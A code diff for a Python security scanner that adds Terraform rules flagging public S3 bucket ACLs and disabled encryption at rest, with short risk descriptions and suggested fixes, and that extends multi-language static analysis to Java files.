+                        description="Bucket ACL exposes stored objects to anonymous Internet users.",
+                        attack_scenario="Любой пользователь интернета может скачать дампы БД, бэкапы и приватные файлы из бакета.",
+                        severity=Severity.CRITICAL,
+                        raw_severity="CRITICAL",
+                        file_path=rel_path,
+                        line_start=idx,
+                        line_end=idx,
+                        recommendation="Set `acl = \"private\"` and enable `aws_s3_bucket_public_access_block`.",
+                        code_snippet=_safe_line_snippet(lines, idx),
+                        suggested_fix='acl = "private"',
+                    ).finalize()
+                )
+            if re.search(r"(?:storage_encrypted|encrypted)\s*=\s*false", line):
+                findings.append(
+                    RichFinding(
+                        tool="trivy",
+                        rule_id="AVD-AWS-0080",
+                        cwe="CWE-311",
+                        owasp="OWASP A02:2021 Cryptographic Failures",
+                        category="IaC / Terraform Cloud",
+                        title="Cloud database or disk volume encryption at rest is disabled",
+                        description="Setting `encrypted = false` / `storage_encrypted = false` leaves snapshots and volumes unencrypted.",
+                        attack_scenario="Утечка снапшота диска или резервной копии позволяет прочитать все данные без ключа KMS.",
+                        severity=Severity.HIGH,
+                        raw_severity="HIGH",
+                        file_path=rel_path,
+                        line_start=idx,
+                        line_end=idx,
+                        recommendation="Enable encryption at rest (`storage_encrypted = true` / `encrypted = true`).",
+                        code_snippet=_safe_line_snippet(lines, idx),
+                        suggested_fix="storage_encrypted = true",
+                    ).finalize()
+                )
+        _ = full_tf
     return findings
 
 
@@ -706,7 +1299,7 @@ def analyze_content_buffer(rel_path: str, content: str) -> tuple[list[RichFindin
             pass
 
     # 2. Multi-language SAST
-    if suffix in {".js", ".jsx", ".ts", ".tsx", ".html", ".go", ".php", ".c", ".cpp", ".h"} and not is_rule_definition_file:
+    if suffix in {".js", ".jsx", ".ts", ".tsx", ".html", ".go", ".php", ".java", ".c", ".cpp", ".h"} and not is_rule_definition_file:
         for idx, line in enumerate(lines, start=1):
             for exts, rule_id, cwe, sev, title, desc, rec, regex, fix in MULTI_LANG_SAST_RULES:
                 if suffix in exts and regex.search(line):
